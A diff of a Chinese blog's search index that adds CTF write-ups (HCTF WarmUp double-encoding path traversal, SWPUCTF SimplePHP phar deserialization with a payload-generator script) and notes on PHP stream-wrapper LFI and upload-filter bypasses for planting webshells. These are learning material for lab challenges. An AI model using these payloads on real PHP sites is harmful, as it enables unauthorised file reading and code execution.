     <url>/2026/05/24/SSTI%E6%BC%8F%E6%B4%9E/</url>
     <content><![CDATA[常用注入模块
@@ -3692,6 +4144,227 @@ Jinja2 字符串拼接操作符：利用 Jinja2 特有的 ~ 符号进行字符�
 ]]></content>
       <tags>
         <tag>SSTI</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>[HCTF 2018]WarmUp(文件包含绕过)</title>
+    <url>/2026/06/02/%5BHCTF%202018%5DWarmUp/</url>
+    <content><![CDATA[题目描述进入题目是一个网页，查看页面源码的注释中发现 source.php，访问后得到完整的 PHP 源代码：
+&lt;?php    highlight_file(__FILE__);    class emmm    &#123;        public static function checkFile(&amp;$page)        &#123;            $whitelist = [&quot;source&quot;=&gt;&quot;source.php&quot;, &quot;hint&quot;=&gt;&quot;hint.php&quot;];            if (! isset($page) || !is_string($page)) &#123;                echo &quot;you can&#x27;t see it&quot;;                return false;            &#125;            if (in_array($page, $whitelist)) &#123;                return true;            &#125;            $_page = mb_substr(                $page,                0,                mb_strpos($page . &#x27;?&#x27;, &#x27;?&#x27;)            );            if (in_array($_page, $whitelist)) &#123;                return true;            &#125;            $_page = urldecode($page);            $_page = mb_substr(                $_page,                0,                mb_strpos($_page . &#x27;?&#x27;, &#x27;?&#x27;)            );            if (in_array($_page, $whitelist)) &#123;                return true;            &#125;            echo &quot;you can&#x27;t see it&quot;;            return false;        &#125;    &#125;    if (! empty($_REQUEST[&#x27;file&#x27;])        &amp;&amp; is_string($_REQUEST[&#x27;file&#x27;])        &amp;&amp; emmm::checkFile($_REQUEST[&#x27;file&#x27;])    ) &#123;        include $_REQUEST[&#x27;file&#x27;];        exit;    &#125; else &#123;        echo &quot;&lt;br&gt;&lt;img src=\&quot;https://i.loli.net/2018/11/01/5bdb0d93dc794.jpg\&quot; /&gt;&quot;;    &#125;   ?&gt;
+
+代码分析白名单中只允许两个文件：source.php 和 hint.php。
+checkFile 函数对传入的 file 参数做了三层检查：
+
+
+
+检查
+处理方式
+绕过思路
+
+
+
+检查1
+直接 in_array($page, $whitelist)
+必须精确匹配白名单
+
+
+检查2
+在第一个 ? 处截断，再匹配白名单
+可以用 source.php?xxx 绕过，但include时 ? 后面的内容会被当作查询字符串丢弃
+
+
+检查3
+先 urldecode，再在 ? 处截断匹配
+利用双重URL编码，使解码后截断匹配白名单，但原始值指向目标文件
+
+
+如果三个检查都通过不了，返回 false。如果任意一个通过，就会 include $_REQUEST[&#39;file&#39;]。
+关键点：
+
+检查2 可以用 source.php?/../../flag 绕过，但PHP的 include 在遇到 ? 时会丢弃后面的内容，所以只能包含白名单文件本身
+检查3 多了一步 urldecode，我们需要利用这个”额外解码”来做文章
+
+理解两次URL解码整个利用的核心在于 PHP 对参数进行了两次 URL 解码，且检查与 include 用的是不同的解码结果：
+
+
+
+阶段
+发生在哪
+结果
+用于
+
+
+
+第①次解码
+PHP解析 $_GET&#x2F;$_REQUEST 时自动完成
+%25 → %，%253F → %3F（字面字符）
+include $_REQUEST[&#39;file&#39;]
+
+
+第②次解码
+checkFile 中手动调用 urldecode($page)
+%3F → ?（真正的问号）
+在 ? 处截断匹配白名单
+
+
+漏洞本质：检查时用的是第②次解码后的值（含 ? 可截断匹配白名单），而 include 用的是第①次解码后的值（%3F 仍是字面字符，作为普通路径组件参与目录遍历）。两次解码结果不同，造成了绕过空间。
+寻找提示首先访问 hint.php：
+得到提示，flag 在名为 ffffllllaaaagggg 的文件中。
+漏洞利用思路利用检查3的双重URL编码绕过：
+
+我们需要传入一个值 V，使得：
+
+urldecode(V) 以 hint.php? 开头 → 截断后匹配白名单 → 通过检查3
+V 本身是一个有效的路径，指向 ffffllllaaaagggg
+
+
+关键构造：
+
+在URL中传入 hint.php%253F/../../../../ffffllllaaaagggg
+%25 是 % 的URL编码，所以PHP一次解码后得到 hint.php%3F/../../../../ffffllllaaaagggg
+这里 %3F 是字面字符 %、3、F，不是 ?
+
+
+
+检查过程逐级分析检查1 — 直接 in_array：&quot;hint.php%3F/../../../../ffffllllaaaagggg&quot; 不在白名单中 → ❌
+检查2 — 在 ? 处截断：mb_strpos(&quot;hint.php%3F/../../../../ffffllllaaaagggg?&quot;, &quot;?&quot;)字符串中没有字面 ?（%3F 是三个普通字符），找到的是追加在末尾的 ?→ 截断后得到完整字符串，不在白名单中 → ❌
+检查3 — URL解码后在 ? 处截断：urldecode(&quot;hint.php%3F/../../../../ffffllllaaaagggg&quot;)→ &quot;hint.php?/../../../../ffffllllaaaagggg&quot;→ 在 ? 处截断得到 &quot;hint.php&quot; → 在白名单中 → ✅ 通过！
+Include 时的路径解析include &quot;hint.php%3F/../../../../ffffllllaaaagggg&quot;
+PHP 内部对包含路径做归一化处理，将 .. 作为目录回溯解析：
+/var/www/html/hint.php%3F/../../../../ffffllllaaaagggg
+
+
+hint.php%3F — 路径组件
+.. → 回到 /var/www/html/
+.. → /var/www/
+.. → /var/
+.. → /
+ffffllllaaaagggg → 拼入路径
+
+最终路径：/ffffllllaaaagggg → 成功读取 flag！
+攻击过程
+拿到 Flag：
+DASCTF&#123;5edecbeb-fe51-49ba-9f80-6ed1ce06e32f&#125;
+
+
+总结这道题考察的是 白名单文件包含 + 双重URL编码绕过 的经典组合：
+
+第一层：直接用 ? 截断可以绕过检查2，但include时 ? 后的内容被丢弃，无法实现任意文件读取
+第二层：检查3有额外的 urldecode，通过将 ? 双重编码（%253F），让解码后的字符串能通过白名单检查，而原始值（一次解码后的 %3F）在include时作为普通字符参与路径解析
+利用 PHP 对 include 路径的归一化机制，用 ../ 回溯目录，最终包含到根目录下的目标文件
+
+这种绕过模式在 CTF 白名单文件包含题目中非常经典，核心就是利用 “解码前后的值不同” —— 检查时用解码后的值匹配白名单，包含时用解码前的值作为文件路径。
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>文件包含</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>[SWPUCTF 2018]SimplePHP(Phar反序列化)</title>
+    <url>/2026/05/19/%5BSWPUCTF%202018%5DSimplePHP,par%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</url>
+    <content><![CDATA[题目入口打开题目是一个 Bootstrap 导航栏，有三个页面：首页、查看文件、上传文件。页面底部有一个注释 &lt;!--flag is in f1ag.php--&gt;，提示 flag 在 f1ag.php 中。
+查看文件的链接是 file.php?file=，参数为空，猜测存在文件包含漏洞。
+源码审计先尝试直接读 file.php 的源码，在 ?file=file.php 中看到它引入了 function.php 和 class.php：
+// file.phpinclude &#x27;function.php&#x27;;include &#x27;class.php&#x27;;ini_set(&#x27;open_basedir&#x27;,&#x27;/var/www/html/&#x27;);$file = $_GET[&quot;file&quot;] ? $_GET[&#x27;file&#x27;] : &quot;&quot;;if(empty($file)) &#123;    echo &quot;&lt;h2&gt;There is no file to show!&lt;h2/&gt;&quot;;&#125;$show = new Show();if(file_exists($file)) &#123;    $show-&gt;source = $file;    $show-&gt;_show();&#125; else if (!empty($file))&#123;    die(&#x27;file doesn\&#x27;t exists.&#x27;);&#125;
+
+核心逻辑：通过 Show 对象的 _show() 方法来展示文件。继续读 class.php：
+// class.phpclass C1e4r&#123;    public $test;    public $str;    public function __construct($name)    &#123;        $this-&gt;str = $name;    &#125;    public function __destruct()    &#123;        $this-&gt;test = $this-&gt;str;        echo $this-&gt;test;    &#125;&#125;class Show&#123;    public $source;    public $str;    public function __construct($file)    &#123;        $this-&gt;source = $file;   //$this-&gt;source = phar://phar.jpg        echo $this-&gt;source;    &#125;    public function __toString()    &#123;        $content = $this-&gt;str[&#x27;str&#x27;]-&gt;source;        return $content;    &#125;    public function __set($key,$value)    &#123;        $this-&gt;$key = $value;    &#125;    public function _show()    &#123;        if(preg_match(&#x27;/http|https|file:|gopher|dict|\.\.|f1ag/i&#x27;,$this-&gt;source)) &#123;            die(&#x27;hacker!&#x27;);        &#125; else &#123;            highlight_file($this-&gt;source);        &#125;    &#125;    public function __wakeup()    &#123;        if(preg_match(&quot;/http|https|file:|gopher|dict|\.\./i&quot;, $this-&gt;source)) &#123;            echo &quot;hacker~&quot;;            $this-&gt;source = &quot;index.php&quot;;        &#125;    &#125;&#125;class Test&#123;    public $file;    public $params;    public function __construct()    &#123;        $this-&gt;params = array();    &#125;    public function __get($key)    &#123;        return $this-&gt;get($key);    &#125;    public function get($key)    &#123;        if(isset($this-&gt;params[$key])) &#123;            $value = $this-&gt;params[$key];        &#125; else &#123;            $value = &quot;index.php&quot;;        &#125;        return $this-&gt;file_get($value);    &#125;    public function file_get($value)    &#123;        $text = base64_encode(file_get_contents($value));        return $text;    &#125;&#125;
+
+再看看 function.php 中的上传逻辑：
+// function.php 核心逻辑function upload_file_do() &#123;    global $_FILES;    $filename = md5($_FILES[&quot;file&quot;][&quot;name&quot;].$_SERVER[&quot;REMOTE_ADDR&quot;]).&quot;.jpg&quot;;    move_uploaded_file($_FILES[&quot;file&quot;][&quot;tmp_name&quot;],&quot;upload/&quot; . $filename);&#125;function upload_file_check() &#123;    $allowed_types = array(&quot;gif&quot;,&quot;jpeg&quot;,&quot;jpg&quot;,&quot;png&quot;);    $temp = explode(&quot;.&quot;,$_FILES[&quot;file&quot;][&quot;name&quot;]);    $extension = end($temp);    if(in_array($extension,$allowed_types)) &#123;        return true;    &#125;    // ...&#125;
+
+代码分析
+_show() 方法的过滤：正则 /http|https|file:|gopher|dict|\.\.|f1ag/i 阻止了直接读取 f1ag.php，常规的 php://filter 伪协议也会因为 file_exists() 检查失败而无法使用。
+
+__construct 中的注释：//$this-&gt;source = phar://phar.jpg，强烈暗示了 Phar 协议的方向。
+
+Test 类中的 file_get()：直接调用 file_get_contents() 读取任意文件并用 base64_encode() 返回，没有任何过滤，是整个攻击链的终点。
+
+上传限制：只检查后缀名，不检查文件内容，可以上传任意内容的 .jpg &#x2F; .gif &#x2F; .png 文件。这正好可以上传 Phar 文件。
+
+文件名规律：md5(原始文件名 . 客户端IP) . &quot;.jpg&quot;，可预测。
+
+
+POP 链分析从终点往起点倒推：
+
+
+
+步骤
+方法
+触发条件
+作用
+
+
+
+终点
+Test::file_get()
+__get() 调用
+读取任意文件，base64 返回
+
+
+4
+Test::__get(&#39;source&#39;)
+访问不存在的 source 属性
+调用 get(&#39;source&#39;)，$params[&#39;source&#39;] 设为目标文件
+
+
+3
+Show::__toString()
+对象被当作字符串
+$this-&gt;str[&#39;str&#39;]-&gt;source 触发 Test 的 __get
+
+
+2
+C1e4r::__destruct()
+对象销毁
+echo $this-&gt;test 触发 Show 的 __toString
+
+
+起点
+Phar 反序列化
+phar:// 协议解析
+触发 __destruct 启动整条链
+
+
+完整调用链：
+phar://upload/xxx.jpg  → 反序列化 C1e4r 对象  → 销毁时调用 C1e4r::__destruct()  → echo Show 对象 触发 Show::__toString()  → $this-&gt;str[&#x27;str&#x27;]-&gt;source 触发 Test::__get(&#x27;source&#x27;)  → Test::get(&#x27;source&#x27;) 调用 file_get(&#x27;/var/www/html/f1ag.php&#x27;)  → base64_encode(file_get_contents(&#x27;f1ag.php&#x27;))  → 输出 base64 编码的源码
+
+构造 Payload&lt;?phpclass C1e4r&#123;    public $test;    public $str;&#125;class Show&#123;    public $source;    public $str;&#125;class Test&#123;    public $file;    public $params;&#125;// 搭建 POP 链$test = new Test();$test-&gt;params = array(&#x27;source&#x27; =&gt; &#x27;/var/www/html/f1ag.php&#x27;);$show = new Show();$show-&gt;str = array(&#x27;str&#x27; =&gt; $test);$c1e4r = new C1e4r();$c1e4r-&gt;str = $show;// 创建 Phar 文件，伪装成 GIF@unlink(&quot;payload.phar&quot;);@unlink(&quot;payload.jpg&quot;);$phar = new Phar(&quot;payload.phar&quot;);$phar-&gt;startBuffering();$phar-&gt;setStub(&quot;GIF89a&lt;?php __HALT_COMPILER(); ?&gt;&quot;);$phar-&gt;setMetadata($c1e4r);$phar-&gt;addFromString(&quot;test.txt&quot;, &quot;test&quot;);$phar-&gt;stopBuffering();rename(&quot;payload.phar&quot;, &quot;payload.jpg&quot;);
+
+运行前需要关闭 phar.readonly：
+php -d phar.readonly=0 gen_phar.php
+
+利用过程
+上传 payload.jpg（后缀 .jpg 通过扩展名检查），上传后文件路径为 upload/md5(payload.jpg + IP).jpg
+
+通过 file.php?file=phar://upload/&lt;hash&gt;.jpg 触发 Phar 反序列化
+
+POP 链自动执行，页面返回 f1ag.php 的 base64 编码内容
+
+解码得到 flag：
+
+
+PD9waHAgDQoJLy8kYSA9ICdmbGFnezcyODkzNmNiLWUxMTUtNDIyOS1iOTliLTE3ODFjNzc2NDdiMn0nOw0KID8+DQoNCg==
+
+解码后：
+&lt;?php//$a = &#x27;flag&#123;728936cb-e115-4229-b99b-1781c77647b2&#125;&#x27;;?&gt;
+
+总结这道题考察的知识点：
+
+PHP 文件包含漏洞与常见过滤的绕过
+Phar 反序列化的原理与利用条件（phar:// 协议 + file_exists 等文件操作函数触发）
+
+以下文件传入phar://任何文件 可以触发phar反序列化文件存在性检查​​  file_exists(), is_file(), is_dir(), stat() ​​文件内容读取​​  file_get_contents(), fopen(), readfile() ​​文件信息获取​​ filesize(), filectime(), filemtime() ​​目录操作​​ fileatime(), scandir(), opendir() ​​其他文件操作​​ unlink(), copy()
+
+POP 链的构造思想——从危险函数（file_get_contents）倒推，利用各种魔术方法（__destruct → __toString → __get）串联调用链
+上传功能的扩展名绕过（黑名单不严 + 内容不检查）
+
+Phar 反序列化的关键在于：只要有一个能操作文件的函数（file_exists、file_get_contents、include 等）的参数可控，且 Phar 文件能被上传到服务器，就能触发反序列化漏洞。
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>反序列化</tag>
       </tags>
   </entry>
   <entry>
@@ -4585,6 +5258,91 @@ function hello() &#123;    console.log(&quot;Hello, Markdown!&quot;);&#125;
       </tags>
   </entry>
   <entry>
+    <title>php伪协议</title>
+    <url>/2026/05/05/php%E4%BC%AA%E5%8D%8F%E8%AE%AE/</url>
+    <content><![CDATA[php伪协议的作用
+PHP 内置了多种 流封装器（Stream Wrappers），用于处理不同的输入&#x2F;输出方式。它们像“协议”一样，允许你用 协议名:&#x2F;&#x2F; 的格式访问各种数据源。
+
+常见的php伪协议
+
+
+伪协议
+作用
+
+
+
+file://
+访问本地文件系统（默认）
+
+
+http:// &#x2F; https://
+访问 HTTP 网络资源
+
+
+php://input
+读取原始 POST 数据（常用于 getshell）
+
+
+php://filter
+对本地文件进行读&#x2F;写时应用过滤器
+
+
+php://stdin &#x2F; php://stdout
+标准输入&#x2F;输出流
+
+
+data://
+将 base64 或纯文本当作文件处理
+
+
+zip:// &#x2F; phar://
+访问压缩包内的文件
+
+
+?file&#x3D;php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;index.php的结构php://filter/convert.base64-encode/resource=index.php│            │                       │└─主协议     └─过滤器                 └─目标资源（要读取的文件）
+
+php:&#x2F;&#x2F;filter：固定协议头。
+
+convert.base64-encode：过滤器，告诉 PHP 在读取文件内容后，对数据进行 base64_encode() 编码。
+
+resource&#x3D;index.php：目标文件，即要读取的原始文件路径。
+
+
+base64 编码的作用
+如果不加过滤器，当 include 或 require 包含一个 PHP 文件时，PHP 会 直接执行该文件中的 PHP 代码，而不是返回源代码。例如 include(‘index.php’) 会运行 index.php 里的逻辑，无法看到其中的 PHP 标签内的内容。而 php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode 会把 文件原始内容（包括  标签）视为字符串，进行 base64 编码后再交给 include。由于 base64 编码后的内容不包含 &lt;?php 标签，PHP 不会执行它，只会输出编码后的字符串。收到该字符串后手动解码，就可以得到完整的源码。
+
+使用场景
+本地文件包含（LFI）漏洞的利用
+
+
+目标存在 include($_GET[‘page’]) 或 file_get_contents($_GET[‘file’]) 等函数。
+
+想读取源码（而不是执行），就用 php:&#x2F;&#x2F;filter。
+
+如果想执行任意 PHP 代码，可以用 php:&#x2F;&#x2F;input、data:&#x2F;&#x2F;、phar:&#x2F;&#x2F; 等。
+
+
+
+绕过文件扩展名限制
+
+
+有些程序会自动拼接后缀（如 .php），php:&#x2F;&#x2F;filter 不受后缀影响（因为过滤器本身不依赖扩展名）。
+
+例如：?file&#x3D;php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;..&#x2F;..&#x2F;..&#x2F;etc&#x2F;passwd 可以直接读取 &#x2F;etc&#x2F;passwd。
+
+
+
+多过滤器链式处理
+
+
+可以叠加多个过滤器，例如：php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode|convert.base64-decode&#x2F;resource&#x3D;index.php（先编码再解码，最后得到原始内容，有时用于绕过 WAF）
+
+]]></content>
+      <tags>
+        <tag>php伪协议</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>php魔术方法</title>
     <url>/2026/05/09/php%E9%AD%94%E6%9C%AF%E6%96%B9%E6%B3%95/</url>
     <content><![CDATA[一.__construct() – 构造函数1.一、定义与触发条件__construct() 是 PHP 类中最常见的魔术方法，在使用 new 关键字实例化对象时自动调用。它通常用于初始化对象的属性、建立数据库连接等。触发 __construct() 的情况：
@@ -4765,91 +5523,6 @@ Cookie验证：模拟登录，保持会话（待学）
 ]]></content>
       <tags>
         <tag>python</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>php伪协议</title>
-    <url>/2026/05/05/php%E4%BC%AA%E5%8D%8F%E8%AE%AE/</url>
-    <content><![CDATA[php伪协议的作用
-PHP 内置了多种 流封装器（Stream Wrappers），用于处理不同的输入&#x2F;输出方式。它们像“协议”一样，允许你用 协议名:&#x2F;&#x2F; 的格式访问各种数据源。
-
-常见的php伪协议
-
-
-伪协议
-作用
-
-
-
-file://
-访问本地文件系统（默认）
-
-
-http:// &#x2F; https://
-访问 HTTP 网络资源
-
-
-php://input
-读取原始 POST 数据（常用于 getshell）
-
-
-php://filter
-对本地文件进行读&#x2F;写时应用过滤器
-
-
-php://stdin &#x2F; php://stdout
-标准输入&#x2F;输出流
-
-
-data://
-将 base64 或纯文本当作文件处理
-
-
-zip:// &#x2F; phar://
-访问压缩包内的文件
-
-
-?file&#x3D;php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;index.php的结构php://filter/convert.base64-encode/resource=index.php│            │                       │└─主协议     └─过滤器                 └─目标资源（要读取的文件）
-
-php:&#x2F;&#x2F;filter：固定协议头。
-
-convert.base64-encode：过滤器，告诉 PHP 在读取文件内容后，对数据进行 base64_encode() 编码。
-
-resource&#x3D;index.php：目标文件，即要读取的原始文件路径。
-
-
-base64 编码的作用
-如果不加过滤器，当 include 或 require 包含一个 PHP 文件时，PHP 会 直接执行该文件中的 PHP 代码，而不是返回源代码。例如 include(‘index.php’) 会运行 index.php 里的逻辑，无法看到其中的 PHP 标签内的内容。而 php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode 会把 文件原始内容（包括  标签）视为字符串，进行 base64 编码后再交给 include。由于 base64 编码后的内容不包含 &lt;?php 标签，PHP 不会执行它，只会输出编码后的字符串。收到该字符串后手动解码，就可以得到完整的源码。
-
-使用场景
-本地文件包含（LFI）漏洞的利用
-
-
-目标存在 include($_GET[‘page’]) 或 file_get_contents($_GET[‘file’]) 等函数。
-
-想读取源码（而不是执行），就用 php:&#x2F;&#x2F;filter。
-
-如果想执行任意 PHP 代码，可以用 php:&#x2F;&#x2F;input、data:&#x2F;&#x2F;、phar:&#x2F;&#x2F; 等。
-
-
-
-绕过文件扩展名限制
-
-
-有些程序会自动拼接后缀（如 .php），php:&#x2F;&#x2F;filter 不受后缀影响（因为过滤器本身不依赖扩展名）。
-
-例如：?file&#x3D;php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;..&#x2F;..&#x2F;..&#x2F;etc&#x2F;passwd 可以直接读取 &#x2F;etc&#x2F;passwd。
-
-
-
-多过滤器链式处理
-
-
-可以叠加多个过滤器，例如：php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode|convert.base64-decode&#x2F;resource&#x3D;index.php（先编码再解码，最后得到原始内容，有时用于绕过 WAF）
-
-]]></content>
-      <tags>
-        <tag>php伪协议</tag>
       </tags>
   </entry>
   <entry>
@@ -5457,60 +6130,6 @@ in_array() 松散比较
       </tags>
   </entry>
   <entry>
-    <title>文件上传漏洞</title>
-    <url>/2026/04/25/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/</url>
-    <content><![CDATA[一.绕过前端js上传适用场景
-文件只用前端JavaScript限制文件的上传类型
-
-实例
-
-禁用后便可无限制上传
-
-二.content-type绕过实例
-
-把content-type改为image&#x2F;jpeg,image&#x2F;png等服务器允许的文件类型，即可绕过
-
-三.特殊后缀绕过适用场景
-服务器采用黑名单限制
-
-方法
-把文件的后缀改为php1~5,绕过黑名单限制，之后系统把文件当成php文件执行
-
-四.htaccess绕过适用场景
-服务器没有禁用htaccess文件
-
-方法
-编写htaccess文件，上传到服务器，使服务器把jpg&#x2F;png文件以php形式执行，再把php木马文件的后缀改为jpg&#x2F;png，上传即可生效
-
-htaccess文件
-
-文件名只能为.htaccess
-生效范围为当前文件夹
-
-
-
-五.user.ini绕过适用场景
-
-服务器没有禁用user.ini文件
-服务器原本有php文件
-
-
-方法
-编写user.ini文件，上传到服务器，使服务器在执行php文件前后，以php形式加载木马文件,然后把php木马文件的后缀改为jpg&#x2F;png绕过黑名单检测，上传即可生效
-
-user.ini文件
-
-文件名只能为.user.ini
-生效范围为当前文件夹
-
-
-
-]]></content>
-      <tags>
-        <tag>文件上传漏洞</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>[安洵杯 2019] easy_serialize_php 反序列化字符逃逸</title>
     <url>/2026/05/17/%E5%AE%89%E6%B4%B5%E6%9D%AF-2019-easy-serialize-php-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E5%AD%97%E7%AC%A6%E9%80%83%E9%80%B8/</url>
     <content><![CDATA[1 题目描述打开题目页面，只有一个 “source_code” 链接，点击可以看到源代码。
@@ -5574,6 +6193,74 @@ PHP 反序列化容错性 — PHP 反序列化时能自动跳过无效字符继�
       </tags>
   </entry>
   <entry>
+    <title>文件上传漏洞</title>
+    <url>/2026/04/25/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/</url>
+    <content><![CDATA[一.绕过前端js上传适用场景
+文件只用前端JavaScript限制文件的上传类型
+
+实例
+
+禁用后便可无限制上传
+
+二.content-type绕过实例
+
+把content-type改为image&#x2F;jpeg,image&#x2F;png等服务器允许的文件类型，即可绕过
+
+三.特殊后缀绕过适用场景
+服务器采用黑名单限制
+
+方法
+把文件的后缀改为php1~5,绕过黑名单限制，之后系统把文件当成php文件执行
+
+四.htaccess绕过适用场景
+服务器没有禁用htaccess文件
+
+方法
+编写htaccess文件，上传到服务器，使服务器把jpg&#x2F;png文件以php形式执行，再把php木马文件的后缀改为jpg&#x2F;png，上传即可生效
+
+htaccess文件
+
+文件名只能为.htaccess
+生效范围为当前文件夹
+
+
+
+五.user.ini绕过适用场景
+
+服务器没有禁用user.ini文件
+服务器原本有php文件
+
+
+方法
+编写user.ini文件，上传到服务器，使服务器在执行php文件前后，以php形式加载木马文件,然后把php木马文件的后缀改为jpg&#x2F;png绕过黑名单检测，上传即可生效
+
+user.ini文件
+
+文件名只能为.user.ini
+生效范围为当前文件夹
+
+
+
+]]></content>
+      <tags>
+        <tag>文件上传漏洞</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>斐波那契函数</title>
+    <url>/2026/03/21/%E6%96%90%E6%B3%A2%E9%82%A3%E5%A5%91%E5%87%BD%E6%95%B0/</url>
+    <content><![CDATA[斐波那契函数的python代码：def f(n):    n1=0    n2=1    a=1        for j in range(2,n+1):        a=n1+n2        n1 = n2        n2 = a    return f&quot;第&#123;n&#125;个斐波那契数为：&#123;a&#125;&quot;
+一.设置变量
+n1 &#x3D; 0 （n1：代表斐波那契数列的第 0 项（f(0)&#x3D;0））
+n2 &#x3D; 1 （代表第 1 项（f(1)&#x3D;1））
+a &#x3D; 1 （代表当前正在计算的项，初始值设为 1，即第 1 项的值。）
+
+注意：a 的初值在后续循环中会被覆盖，但对 n&#x3D;1 的情况，循环不执行，直接输出 a&#x3D;1，正好对应 f(1)。二. 设置循环range(2, n + 1) 生成从 2 到 n 的整数序列（包含 2，不包含 n+1 但步长为 1，所以当 n&gt;&#x3D;2 时，循环至少执行一次）。每次循环：1. a &#x3D; n1 + n2:计算当前项的值（即前两项之和）。2. n1 &#x3D; n2:将原 n2 的值赋给 n1，为下一次计算做准备（相当于前一项指针后移）。3. n2 &#x3D; a将刚计算出的当前项值赋给 n2，使之成为下一轮计算的“前一项”。循环变量 j 仅用于控制循环次数，未在循环体内使用。]]></content>
+      <tags>
+        <tag>python</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>[极客大挑战 2019]PHP,wakeup绕过</title>
     <url>/2026/05/16/%E6%9E%81%E5%AE%A2%E5%A4%A7%E6%8C%91%E6%88%98-2019-PHP-wakeup%E7%BB%95%E8%BF%87/</url>
     <content><![CDATA[进入题目，就有页面提示“所以我有一个良好的备份网站的习惯”,是所以网站可能存在网站源码备份
@@ -5597,20 +6284,6 @@ get传输序列化payload，得到flag
       <tags>
         <tag>解题wp</tag>
         <tag>反序列化</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>斐波那契函数</title>
-    <url>/2026/03/21/%E6%96%90%E6%B3%A2%E9%82%A3%E5%A5%91%E5%87%BD%E6%95%B0/</url>
-    <content><![CDATA[斐波那契函数的python代码：def f(n):    n1=0    n2=1    a=1        for j in range(2,n+1):        a=n1+n2        n1 = n2        n2 = a    return f&quot;第&#123;n&#125;个斐波那契数为：&#123;a&#125;&quot;
-一.设置变量
-n1 &#x3D; 0 （n1：代表斐波那契数列的第 0 项（f(0)&#x3D;0））
-n2 &#x3D; 1 （代表第 1 项（f(1)&#x3D;1））
-a &#x3D; 1 （代表当前正在计算的项，初始值设为 1，即第 1 项的值。）
-
-注意：a 的初值在后续循环中会被覆盖，但对 n&#x3D;1 的情况，循环不执行，直接输出 a&#x3D;1，正好对应 f(1)。二. 设置循环range(2, n + 1) 生成从 2 到 n 的整数序列（包含 2，不包含 n+1 但步长为 1，所以当 n&gt;&#x3D;2 时，循环至少执行一次）。每次循环：1. a &#x3D; n1 + n2:计算当前项的值（即前两项之和）。2. n1 &#x3D; n2:将原 n2 的值赋给 n1，为下一次计算做准备（相当于前一项指针后移）。3. n2 &#x3D; a将刚计算出的当前项值赋给 n2，使之成为下一轮计算的“前一项”。循环变量 j 仅用于控制循环次数，未在循环体内使用。]]></content>
-      <tags>
-        <tag>python</tag>
       </tags>
   </entry>
   <entry>
